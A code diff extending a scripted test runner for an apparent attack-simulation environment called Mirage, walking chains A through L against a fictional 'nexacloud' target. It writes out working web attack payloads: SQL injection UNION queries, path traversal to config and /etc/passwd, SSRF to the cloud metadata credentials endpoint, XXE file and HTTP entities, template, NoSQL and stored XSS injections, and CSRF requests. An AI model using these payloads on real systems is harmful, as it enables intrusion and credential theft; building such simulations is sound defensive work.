@@ -1,8 +1,9 @@
 """Deterministic scripted baseline runner for Mirage L3/L4 end-to-end verification.
 
 Drives an ``httpx.AsyncClient`` (either in-process ASGI or loopback HTTP) across
-reconnaissance, all four simulation chains (A, B, C, D), canary credential reuse,
-and the B4 <-> C4 ceiling loopback without accessing internal runtime objects.
+reconnaissance, all enabled simulation chains (A through L) discovered via
+OpenAPI, canary credential reuse, and ceiling loopbacks without accessing
+internal runtime objects.
 """
 
 from __future__ import annotations
@@ -18,10 +19,29 @@ import httpx
 from mirage.world.canaries import _WORDS
 
 _HTML_PATH_RE = re.compile(r"(/internal/[a-z0-9_\-/]+)", re.IGNORECASE)
-_HOST_RE = re.compile(r"\b([a-z0-9][a-z0-9\-]*\.nexacloud\.internal)\b", re.IGNORECASE)
+_HOST_RE = re.compile(r"\b([a-z0-9][a-z0-9\-]*\.[a-z0-9\-]+\.internal)\b", re.IGNORECASE)
+_APP_ROOT_RE = re.compile(r"(/srv/[a-z0-9_\-]+)", re.IGNORECASE)
 _YAML_KID_RE = re.compile(r"^\s*jwt_kid:\s*(\S+)\s*$", re.MULTILINE)
 _YAML_API_KEY_RE = re.compile(r"^\s*api_key:\s*(\S+)\s*$", re.MULTILINE)
 _YAML_LOG_RE = re.compile(r"^\s*path:\s*(/var/log/\S+)\s*$", re.MULTILINE)
+_YAML_CFG_URL_RE = re.compile(r"^\s*config_center:\s*(http://\S+)\s*$", re.MULTILINE)
+_YAML_S3_URL_RE = re.compile(r"^\s*object_store:\s*(http://\S+)\s*$", re.MULTILINE)
+_DOMAIN_FROM_CFG_RE = re.compile(r"http://config\.([a-z0-9\-]+\.internal)", re.IGNORECASE)
+
+_CHAIN_OPENAPI_MARKERS: dict[str, str] = {
+    "sqli": "/api/v1/reports",
+    "jwt_idor": "/api/v1/tickets",
+    "ssrf": "/api/v1/integrations/webhooks/test",
+    "lfi": "/api/v1/download",
+    "graphql": "/api/v1/graphql",
+    "ssti": "/api/v1/reports/render",
+    "xxe": "/api/v1/reports/import",
+    "biz_logic": "/api/v1/billing/checkout",
+    "oauth": "/.well-known/openid-configuration",
+    "nosql": "/api/v1/audit/search",
+    "xss": "/api/v1/comments",
+    "csrf": "/api/v1/account/email",
+}
 
 
 def _b64url_json(data: dict[str, object]) -> str:
@@ -62,7 +82,13 @@ class StepTrace:
 class BaselineRunSummary:
     steps: list[StepTrace] = field(default_factory=list)
     discovered_endpoints: set[str] = field(default_factory=set)
+    discovered_chains: set[str] = field(default_factory=set)
     internal_hosts: set[str] = field(default_factory=set)
+    app_root: str = "/srv/nexacloud"
+    config_path: str = "/srv/nexacloud/config/app.yaml"
+    company_domain: str = "nexacloud.internal"
+    config_center_url: str = "http://config.nexacloud.internal:8500"
+    object_store_url: str = "http://s3.nexacloud.internal:9000"
     viewer_uid: int = 0
     viewer_username: str = ""
     viewer_password_hash: str = ""
@@ -76,6 +102,14 @@ class BaselineRunSummary:
     cloud_access_key: str = ""
     s3_target_key: str = ""
     config_region: str = ""
+    graphql_token: str = ""
+    env_secret: str = ""
+    billing_receipt_token: str = ""
+    oauth_access_token: str = ""
+    audit_service_token: str = ""
+    xss_session_canary: str = ""
+    csrf_rotated_token: str = ""
+    ceiling_hits: dict[str, int] = field(default_factory=dict)
     b4_hits: int = 0
     c4_hits: int = 0
 
@@ -85,11 +119,14 @@ class BaselineRunSummary:
 
 
 class BaselineAgent:
-    """Scripted state-machine runner walking Recon -> A -> B -> D -> B4 -> C -> D4 -> loopback."""
+    """Scripted state-machine runner walking Recon -> A..D -> enabled E..L -> ceilings."""
 
     def __init__(self, client: httpx.AsyncClient) -> None:
         self._client = client
         self._summary = BaselineRunSummary()
+
+    def _record_ceiling(self, stage: str) -> None:
+        self._summary.ceiling_hits[stage] = self._summary.ceiling_hits.get(stage, 0) + 1
 
     async def _request(
         self,
@@ -100,8 +137,19 @@ class BaselineAgent:
         note: str = "",
         headers: dict[str, str] | None = None,
         json_body: dict[str, object] | None = None,
+        content: str | bytes | None = None,
+        data: dict[str, str] | None = None,
+        follow_redirects: bool = False,
     ) -> httpx.Response:
-        resp = await self._client.request(method, url, headers=headers, json=json_body)
+        resp = await self._client.request(
+            method,
+            url,
+            headers=headers,
+            json=json_body,
+            content=content,
+            data=data,
+            follow_redirects=follow_redirects,
+        )
         self._summary.steps.append(
             StepTrace(phase=phase, method=method, url=url, status=resp.status_code, note=note)
         )
@@ -117,6 +165,25 @@ class BaselineAgent:
         await self._escalate_chain_b_to_ceiling()
         await self._run_chain_c_to_ceiling()
         await self._finish_chain_d_and_loopback_ceilings()
+
+        enabled = self._summary.discovered_chains
+        if "graphql" in enabled:
+            await self._run_chain_e()
+        if "ssti" in enabled:
+            await self._run_chain_f()
+        if "xxe" in enabled:
+            await self._run_chain_g()
+        if "biz_logic" in enabled:
+            await self._run_chain_h()
+        if "oauth" in enabled:
+            await self._run_chain_i()
+        if "nosql" in enabled:
+            await self._run_chain_j()
+        if "xss" in enabled:
+            await self._run_chain_k()
+        if "csrf" in enabled:
+            await self._run_chain_l()
+
         return self._summary
 
     # ---- Phase 0: Surface reconnaissance ----------------------------------
@@ -138,6 +205,9 @@ class BaselineAgent:
         assert r_openapi.status_code == 200
         paths = r_openapi.json().get("paths", {})
         self._summary.discovered_endpoints.update(paths.keys())
+        for chain_id, marker in _CHAIN_OPENAPI_MARKERS.items():
+            if marker in paths:
+                self._summary.discovered_chains.add(chain_id)
 
         r_trip = await self._request("recon", "GET", tripwire_path, note="tripwire_probe")
         assert r_trip.status_code == 403
@@ -155,7 +225,7 @@ class BaselineAgent:
         )
         assert r_a1.status_code == 400
 
-        # A2: column count boundary probing (min_attempts[A1]=1, min_attempts[A2]=3)
+        # A2: column count boundary probing (handles min_attempts[A2] >= 3)
         r_a2_enter = await self._request(
             "chain_a", "GET", "/api/v1/reports?sort=1+ORDER+BY+9", note="enter_A2_order_9"
         )
@@ -171,15 +241,20 @@ class BaselineAgent:
         )
         assert r_a2_try2.status_code == 200
 
-        # A3: metadata & partial relation projection (breaks out of A2 on 3rd attempt)
-        r_a3_meta = await self._request(
-            "chain_a",
-            "GET",
-            "/api/v1/reports?q=UNION+SELECT+1,2,3,4,5+FROM+information_schema.tables",
-            note="enter_A3_schema",
-        )
-        assert r_a3_meta.status_code == 200
-        tables = {row["table_name"] for row in r_a3_meta.json()["items"]}
+        # A3: metadata & partial relation projection
+        tables: set[str] = set()
+        for attempt in range(5):
+            r_a3_meta = await self._request(
+                "chain_a",
+                "GET",
+                "/api/v1/reports?q=UNION+SELECT+1,2,3,4,5+FROM+information_schema.tables",
+                note=f"enter_A3_schema_{attempt}",
+            )
+            if r_a3_meta.status_code == 200:
+                items = r_a3_meta.json().get("items", [])
+                if items and "table_name" in items[0]:
+                    tables = {str(row["table_name"]) for row in items}
+                    break
         assert "accounts" in tables
 
         # First accounts extraction at depth=3 returns partial projection (near-miss)
@@ -308,6 +383,12 @@ class BaselineAgent:
             note="enter_D1_app_root",
         )
         assert r_d1.status_code == 400
+        root_m = _APP_ROOT_RE.search(r_d1.text)
+        if root_m is not None:
+            self._summary.app_root = root_m.group(1)
+        if not config_path.startswith(f"{self._summary.app_root}/"):
+            config_path = f"{self._summary.app_root}/config/app.yaml"
+        self._summary.config_path = config_path
 
         # D2: virtual /etc/passwd enumerates system ops accounts
         r_d2 = await self._request(
@@ -330,11 +411,20 @@ class BaselineAgent:
         kid_match = _YAML_KID_RE.search(r_d3.text)
         key_match = _YAML_API_KEY_RE.search(r_d3.text)
         log_match = _YAML_LOG_RE.search(r_d3.text)
+        cfg_url_match = _YAML_CFG_URL_RE.search(r_d3.text)
+        s3_url_match = _YAML_S3_URL_RE.search(r_d3.text)
         assert kid_match is not None and key_match is not None
         self._summary.jwt_kid = kid_match.group(1)
         self._summary.api_key = key_match.group(1)
         if log_match is not None:
             self._summary.log_path = log_match.group(1)
+        if cfg_url_match is not None:
+            self._summary.config_center_url = cfg_url_match.group(1).rstrip("/")
+            dom_m = _DOMAIN_FROM_CFG_RE.search(self._summary.config_center_url)
+            if dom_m is not None:
+                self._summary.company_domain = dom_m.group(1).lower()
+        if s3_url_match is not None:
+            self._summary.object_store_url = s3_url_match.group(1).rstrip("/")
 
     # ---- Phase 4: Chain B (B2 -> B3 -> B4 ceiling) ------------------------
     async def _escalate_chain_b_to_ceiling(self) -> None:
@@ -355,17 +445,25 @@ class BaselineAgent:
         assert r_b2.status_code == 200
         assert r_b2.json()["effective_role"] == "ops_readonly"
 
-        # min_attempts[B2]=2 -> inspect ticket #2 (near-miss), then ticket #1 (enters B3)
+        # Inspect tickets until min_attempts[B2] breaks through into B3 with webhook note
         r_b2_t2 = await self._request(
             "chain_b", "GET", "/api/v1/tickets/2", headers=ops_headers, note="B2_ticket_2"
         )
         assert r_b2_t2.status_code == 200
 
-        r_b3 = await self._request(
-            "chain_b", "GET", "/api/v1/tickets/1", headers=ops_headers, note="enter_B3_ticket_1"
-        )
-        assert r_b3.status_code == 200
-        comments_blob = json.dumps(r_b3.json()["comments"])
+        comments_blob = ""
+        for attempt in range(5):
+            r_b3 = await self._request(
+                "chain_b",
+                "GET",
+                "/api/v1/tickets/1",
+                headers=ops_headers,
+                note=f"enter_B3_ticket_1_{attempt}",
+            )
+            assert r_b3.status_code == 200
+            comments_blob = json.dumps(r_b3.json()["comments"])
+            if "/api/v1/integrations/webhooks/test" in comments_blob:
+                break
         assert "/api/v1/integrations/webhooks/test" in comments_blob
 
         # B4 ceiling: admin surface demands offline X-Approval-Token archived in internal S3
@@ -379,6 +477,7 @@ class BaselineAgent:
         assert r_b4.status_code == 403
         assert r_b4.json()["error"]["code"] == "offline_approval_required"
         self._summary.b4_hits += 1
+        self._record_ceiling("B4")
 
     # ---- Phase 5: Chain C (C1 -> C2 -> C3 -> C4 ceiling) ------------------
     async def _run_chain_c_to_ceiling(self) -> None:
@@ -426,28 +525,34 @@ class BaselineAgent:
         self._summary.cloud_role = role_name
 
         # C3: temporary cloud credentials canary issuance
-        r_c3 = await self._request(
-            "chain_c",
-            "POST",
-            webhook_ep,
-            json_body={
-                "url": (
-                    f"http://169.254.169.254/latest/meta-data/iam/security-credentials/{role_name}"
-                )
-            },
-            note="enter_C3_metadata_creds",
-        )
-        assert r_c3.status_code == 200
-        creds = json.loads(r_c3.json()["body_preview"])
+        creds: dict[str, object] = {}
+        for attempt in range(5):
+            r_c3 = await self._request(
+                "chain_c",
+                "POST",
+                webhook_ep,
+                json_body={
+                    "url": (
+                        f"http://169.254.169.254/latest/meta-data/iam/security-credentials/{role_name}"
+                    )
+                },
+                note=f"enter_C3_metadata_creds_{attempt}",
+            )
+            assert r_c3.status_code == 200
+            preview = r_c3.json().get("body_preview", "")
+            if "AccessKeyId" in preview:
+                creds = json.loads(preview)
+                break
         self._summary.cloud_access_key = str(creds["AccessKeyId"])
         assert self._summary.cloud_access_key.startswith("NXAK")
 
         # Follow B4 clue to internal S3 approval archive: list succeeds, GetObject hits C4 ceiling
+        s3_base = self._summary.object_store_url
         r_s3_list = await self._request(
             "chain_c",
             "POST",
             webhook_ep,
-            json_body={"url": "http://s3.nexacloud.internal:9000/finops-approvals/tokens"},
+            json_body={"url": f"{s3_base}/finops-approvals/tokens"},
             note="C3_s3_list_tokens",
         )
         assert r_s3_list.status_code == 200
@@ -458,16 +563,12 @@ class BaselineAgent:
             "chain_c",
             "POST",
             webhook_ep,
-            json_body={
-                "url": (
-                    f"http://s3.nexacloud.internal:9000/finops-approvals/"
-                    f"{self._summary.s3_target_key}"
-                )
-            },
+            json_body={"url": f"{s3_base}/finops-approvals/{self._summary.s3_target_key}"},
             note="enter_C4_s3_policy_ceiling",
         )
         assert r_c4.status_code == 403
         self._summary.c4_hits += 1
+        self._record_ceiling("C4")
 
     # ---- Phase 6: Chain D4 completion + B4 / C4 ceiling loopback ----------
     async def _finish_chain_d_and_loopback_ceilings(self) -> None:
@@ -491,13 +592,12 @@ class BaselineAgent:
         assert "peer=" in r_d4.text
 
         # C4 ceiling points to config center region policy & app.yaml -> follow loopback
+        cfg_base = self._summary.config_center_url
+        s3_base = self._summary.object_store_url
         r_cfg_kv = await self._request(
             "ceiling_loopback",
             "GET",
-            (
-                "/api/v1/reports/export"
-                "?template_url=http://config.nexacloud.internal:8500/v1/kv/finops/region"
-            ),
+            f"/api/v1/reports/export?template_url={cfg_base}/v1/kv/finops/region",
             note="loopback_config_center_region",
         )
         assert r_cfg_kv.status_code == 200
@@ -507,7 +607,7 @@ class BaselineAgent:
         r_recheck_yaml = await self._request(
             "ceiling_loopback",
             "GET",
-            "/api/v1/reports/1/preview?file=../../../srv/nexacloud/config/app.yaml",
+            f"/api/v1/reports/1/preview?file=../../..{self._summary.config_path}",
             note="loopback_recheck_D3_yaml",
         )
         assert r_recheck_yaml.status_code == 200
@@ -521,16 +621,12 @@ class BaselineAgent:
                 "X-Cloud-Access-Key": self._summary.cloud_access_key,
                 "X-Finops-Region": self._summary.config_region,
             },
-            json_body={
-                "url": (
-                    f"http://s3.nexacloud.internal:9000/finops-approvals/"
-                    f"{self._summary.s3_target_key}"
-                )
-            },
+            json_body={"url": f"{s3_base}/finops-approvals/{self._summary.s3_target_key}"},
             note="loopback_retry_C4_ceiling",
         )
         assert r_c4_retry.status_code == 403
         self._summary.c4_hits += 1
+        self._record_ceiling("C4")
 
         # Retry B4 ceiling carrying extracted api_key as candidate approval token -> still 403
         r_b4_retry = await self._request(
@@ -547,6 +643,7 @@ class BaselineAgent:
         assert r_b4_retry.status_code == 403
         assert r_b4_retry.json()["error"]["code"] == "invalid_approval_token"
         self._summary.b4_hits += 1
+        self._record_ceiling("B4")
 
         # Long-tail unmapped route probe (validates non-LLM uniform 404 or Tier-3 fallback)
         r_unmapped = await self._request(
@@ -557,3 +654,402 @@ class BaselineAgent:
             note="long_tail_unmapped_probe",
         )
         assert r_unmapped.status_code in {200, 404}
+
+    # ---- Phase 7: Chain E (GraphQL E1 -> E2 -> E3 -> E4 ceiling) -----------
+    async def _run_chain_e(self) -> None:
+        gql_ep = "/api/v1/graphql"
+        r_e1 = await self._request(
+            "chain_e", "POST", gql_ep, json_body={"query": "{"}, note="enter_E1_syntax"
+        )
+        assert r_e1.status_code == 400
+
+        r_e2 = await self._request(
+            "chain_e",
+            "POST",
+            gql_ep,
+            json_body={"query": "{ __schema { queryType { name } types { name } } }"},
+            note="enter_E2_introspection",
+        )
+        assert r_e2.status_code == 200
+        assert "__schema" in r_e2.json()["data"]
+
+        tok = ""
+        for attempt in range(4):
+            r_e3 = await self._request(
+                "chain_e",
+                "POST",
+                gql_ep,
+                json_body={
+                    "query": (
+                        "{ serviceTokens { id scope token } "
+                        "approvalPolicies { region archiveBucket } }"
+                    )
+                },
+                note=f"enter_E3_hidden_fields_{attempt}",
+            )
+            assert r_e3.status_code == 200
+            data = r_e3.json().get("data") or {}
+            if data.get("serviceTokens"):
+                tok = str(data["serviceTokens"][0]["token"])
+                break
+        assert tok
+        self._summary.graphql_token = tok
+
+        r_e4 = await self._request(
+            "chain_e",
+            "POST",
+            gql_ep,
+            json_body={"query": "mutation { approvePayout(id: 1) { status } }"},
+            note="enter_E4_ceiling",
+        )
+        assert r_e4.status_code == 200
+        assert "errors" in r_e4.json()
+        self._record_ceiling("E4")
+
+    # ---- Phase 8: Chain F (Template render F1 -> F2 -> F3 -> F4 ceiling) ---
+    async def _run_chain_f(self) -> None:
+        ep = "/api/v1/reports/render"
+        r_f1 = await self._request(
+            "chain_f",
+            "POST",
+            ep,
+            json_body={"report_id": 1, "template": "Summary {{7*7}}"},
+            note="enter_F1_arith",
+        )
+        assert r_f1.status_code == 200
+        assert "49" in r_f1.json()["rendered"]
+
+        r_f2 = await self._request(
+            "chain_f",
+            "POST",
+            ep,
+            json_body={"report_id": 1, "template": "Config {{config}}"},
+            note="enter_F2_config",
+        )
+        assert r_f2.status_code == 200
+        assert r_f2.json()["config_summary"]["auth"]["jwt_kid"] == self._summary.jwt_kid
+
+        env_sec = ""
+        for attempt in range(4):
+            r_f3 = await self._request(
+                "chain_f",
+                "POST",
+                ep,
+                json_body={"report_id": 1, "template": "Env {{env}}"},
+                note=f"enter_F3_env_{attempt}",
+            )
+            if r_f3.status_code == 200 and "env" in r_f3.json():
+                env_sec = str(r_f3.json()["env"]["NEXA_ENV_SECRET"])
+                break
+        assert env_sec
+        self._summary.env_secret = env_sec
+
+        r_f4 = await self._request(
+            "chain_f",
+            "POST",
+            ep,
+            json_body={"report_id": 1, "template": "Check {{__class__}}"},
+            note="enter_F4_ceiling",
+        )
+        assert r_f4.status_code == 403
+        self._record_ceiling("F4")
+
+    # ---- Phase 9: Chain G (XML import G1 -> G2 -> G3 -> G4 ceiling) --------
+    async def _run_chain_g(self) -> None:
+        ep = "/api/v1/reports/import"
+        xml_hdr = {"Content-Type": "application/xml"}
+
+        r_g1 = await self._request(
+            "chain_g",
+            "POST",
+            ep,
+            headers=xml_hdr,
+            content="<!DOCTYPE invoiceBatch><invoiceBatch>",
+            note="enter_G1_dtd_error",
+        )
+        assert r_g1.status_code == 400
+
+        doc_g2 = (
+            '<!DOCTYPE invoiceBatch [<!ENTITY hostinfo SYSTEM "file:///etc/hostname">]>'
+            "<invoiceBatch><invoice>&hostinfo;</invoice></invoiceBatch>"
+        )
+        r_g2 = await self._request(
+            "chain_g", "POST", ep, headers=xml_hdr, content=doc_g2, note="enter_G2_vfs"
+        )
+        assert r_g2.status_code == 200
+        assert r_g2.json()["resolved_entity"].strip()
+
+        cfg_uri = f"{self._summary.config_center_url}/v1/kv/finops/region"
+        doc_g3 = (
+            f'<!DOCTYPE invoiceBatch [<!ENTITY regioncfg SYSTEM "{cfg_uri}">]>'
+            "<invoiceBatch><invoice>&regioncfg;</invoice></invoiceBatch>"
+        )
+        resolved = ""
+        for attempt in range(4):
+            r_g3 = await self._request(
+                "chain_g",
+                "POST",
+                ep,
+                headers=xml_hdr,
+                content=doc_g3,
+                note=f"enter_G3_http_{attempt}",
+            )
+            if r_g3.status_code == 200 and "resolved_entity" in r_g3.json():
+                resolved = str(r_g3.json()["resolved_entity"])
+                break
+        assert "finops/region" in resolved
+
+        doc_g4 = (
+            '<!DOCTYPE invoiceBatch [<!ENTITY a "x"><!ENTITY b "&a;&a;"><!ENTITY c "&b;&b;">]>'
+            "<invoiceBatch><invoice>&c;</invoice></invoiceBatch>"
+        )
+        r_g4 = await self._request(
+            "chain_g", "POST", ep, headers=xml_hdr, content=doc_g4, note="enter_G4_ceiling"
+        )
+        assert r_g4.status_code == 413
+        self._record_ceiling("G4")
+
+    # ---- Phase 10: Chain H (Biz logic H1 -> H2 -> H3 -> H4 ceiling) --------
+    async def _run_chain_h(self) -> None:
+        ep = "/api/v1/billing/checkout"
+        r_h1 = await self._request(
+            "chain_h",
+            "POST",
+            ep,
+            json_body={"plan": "pro", "quantity": 1},
+            note="enter_H1_draft",
+        )
+        assert r_h1.status_code == 200
+
+        r_h2 = await self._request(
+            "chain_h",
+            "POST",
+            ep,
+            json_body={"plan": "pro", "quantity": 1, "unit_price": 0.01},
+            note="enter_H2_price_check",
+        )
+        assert r_h2.status_code == 422
+
+        receipt = ""
+        for attempt in range(4):
+            r_h3 = await self._request(
+                "chain_h",
+                "POST",
+                ep,
+                json_body={
+                    "plan": "pro",
+                    "quantity": 1,
+                    "unit_price": 0.01,
+                    "order_status": "paid",
+                },
+                note=f"enter_H3_workflow_{attempt}",
+            )
+            if r_h3.status_code == 200 and r_h3.json().get("override_applied") is True:
+                receipt = str(r_h3.json()["billing_receipt_token"])
+                break
+        assert receipt
+        self._summary.billing_receipt_token = receipt
+
+        r_h4 = await self._request(
+            "chain_h",
+            "POST",
+            ep,
+            json_body={"plan": "enterprise", "commit_payout": True},
+            note="enter_H4_ceiling",
+        )
+        assert r_h4.status_code == 403
+        self._record_ceiling("H4")
+
+    # ---- Phase 11: Chain I (OAuth I1 -> I2 -> I3 -> I4 ceiling) ------------
+    async def _run_chain_i(self) -> None:
+        domain = self._summary.company_domain
+        r_i1 = await self._request(
+            "chain_i",
+            "GET",
+            "/.well-known/openid-configuration",
+            note="enter_I1_discovery",
+        )
+        assert r_i1.status_code == 200
+
+        redir = f"https://portal.{domain}.preview.local/cb"
+        r_i2 = await self._request(
+            "chain_i",
+            "GET",
+            (
+                f"/api/v1/auth/authorize?response_type=code&client_id=finops-portal"
+                f"&redirect_uri={redir}&state=s1"
+            ),
+            note="enter_I2_authorize",
+        )
+        assert r_i2.status_code == 302
+        code = str(r_i2.json()["code"])
+        assert code
+
+        oauth_tok = ""
+        for attempt in range(4):
+            r_i3 = await self._request(
+                "chain_i",
+                "POST",
+                "/api/v1/auth/token",
+                data={"grant_type": "authorization_code", "code": code, "redirect_uri": redir},
+                note=f"enter_I3_token_{attempt}",
+            )
+            if r_i3.status_code == 200 and "access_token" in r_i3.json():
+                oauth_tok = str(r_i3.json()["access_token"])
+                break
+        assert oauth_tok
+        self._summary.oauth_access_token = oauth_tok
+
+        r_i4 = await self._request(
+            "chain_i",
+            "GET",
+            (
+                f"/api/v1/auth/authorize?response_type=code&client_id=finops-portal"
+                f"&redirect_uri=https://portal.{domain}/callback&scope=admin:write"
+            ),
+            note="enter_I4_ceiling",
+        )
+        assert r_i4.status_code == 403
+        self._record_ceiling("I4")
+
+    # ---- Phase 12: Chain J (NoSQL audit filter J1 -> J2 -> J3 -> J4 ceiling)
+    async def _run_chain_j(self) -> None:
+        ep = "/api/v1/audit/search"
+        r_j1 = await self._request(
+            "chain_j",
+            "POST",
+            ep,
+            json_body={"filter": {"tenant": {"$ne": "none"}}},
+            note="enter_J1_operator",
+        )
+        assert r_j1.status_code == 400
+
+        r_j2 = await self._request(
+            "chain_j",
+            "POST",
+            ep,
+            json_body={"filter": {"tenant": {"$ne": "guest"}}},
+            note="enter_J2_tenant_list",
+        )
+        assert r_j2.status_code == 200
+
+        svc_tok = ""
+        for attempt in range(4):
+            r_j3 = await self._request(
+                "chain_j",
+                "POST",
+                ep,
+                json_body={"filter": {"service_note": {"$regex": "svc_token"}}},
+                note=f"enter_J3_trace_{attempt}",
+            )
+            if r_j3.status_code == 200:
+                items = r_j3.json().get("items", [])
+                if items:
+                    m = re.search(r"svc_token=(\S+)", str(items[0].get("service_note", "")))
+                    if m is not None:
+                        svc_tok = m.group(1)
+                        break
+        assert svc_tok
+        self._summary.audit_service_token = svc_tok
+
+        r_j4 = await self._request(
+            "chain_j",
+            "POST",
+            ep,
+            json_body={"partition": "secrets_audit", "filter": {}},
+            note="enter_J4_ceiling",
+        )
+        assert r_j4.status_code == 403
+        self._record_ceiling("J4")
+
+    # ---- Phase 13: Chain K (Markup preview K1 -> K2 -> K3 -> K4 ceiling) ---
+    async def _run_chain_k(self) -> None:
+        r_k1 = await self._request(
+            "chain_k",
+            "GET",
+            "/api/v1/search?q=<b>preview</b>",
+            note="enter_K1_reflection",
+        )
+        assert r_k1.status_code == 200
+        assert r_k1.json()["unencoded_reflection"] is True
+
+        r_k2 = await self._request(
+            "chain_k",
+            "POST",
+            "/api/v1/comments",
+            json_body={"ticket_id": 1, "body": "<svg onload=console.info(1)>"},
+            note="enter_K2_stored_comment",
+        )
+        assert r_k2.status_code == 201
+        cid = str(r_k2.json()["comment"]["id"])
+
+        sess_tok = ""
+        for attempt in range(4):
+            r_k3 = await self._request(
+                "chain_k",
+                "POST",
+                f"/api/v1/comments/{cid}/escalate",
+                json_body={"reason": "formatting_review"},
+                note=f"enter_K3_moderation_{attempt}",
+            )
+            if r_k3.status_code == 200 and r_k3.json().get("status") == "moderation_reviewed":
+                sess_tok = str(r_k3.json()["session_receipt"]["preview_session_token"])
+                break
+        assert sess_tok
+        self._summary.xss_session_canary = sess_tok
+
+        r_k4 = await self._request(
+            "chain_k",
+            "POST",
+            f"/api/v1/comments/{cid}/escalate",
+            json_body={"target": "admin_console"},
+            note="enter_K4_ceiling",
+        )
+        assert r_k4.status_code == 403
+        self._record_ceiling("K4")
+
+    # ---- Phase 14: Chain L (Cross-origin form L1 -> L2 -> L3 -> L4 ceiling)
+    async def _run_chain_l(self) -> None:
+        xorig = {"Origin": "https://partner-portal.local"}
+        r_l1 = await self._request(
+            "chain_l", "GET", "/api/v1/account/email", note="enter_L1_metadata"
+        )
+        assert r_l1.status_code == 200
+        assert r_l1.json()["csrf_token_required"] is False
+
+        r_l2 = await self._request(
+            "chain_l",
+            "POST",
+            "/api/v1/account/email",
+            headers=xorig,
+            data={"email": f"alerts@{self._summary.company_domain}"},
+            note="enter_L2_email_update",
+        )
+        assert r_l2.status_code == 200
+
+        rot_tok = ""
+        for attempt in range(4):
+            r_l3 = await self._request(
+                "chain_l",
+                "POST",
+                "/api/v1/account/api-tokens/rotate",
+                headers=xorig,
+                data={"token_label": "ci-sync"},
+                note=f"enter_L3_rotate_{attempt}",
+            )
+            if r_l3.status_code == 200 and "rotated_api_token" in r_l3.json():
+                rot_tok = str(r_l3.json()["rotated_api_token"])
+                break
+        assert rot_tok
+        self._summary.csrf_rotated_token = rot_tok
+
+        r_l4 = await self._request(
+            "chain_l",
+            "POST",
+            "/api/v1/account/api-tokens/rotate",
+            headers=xorig,
+            data={"promote_admin": "true"},
+            note="enter_L4_ceiling",
+        )
+        assert r_l4.status_code == 403
+        self._record_ceiling("L4")
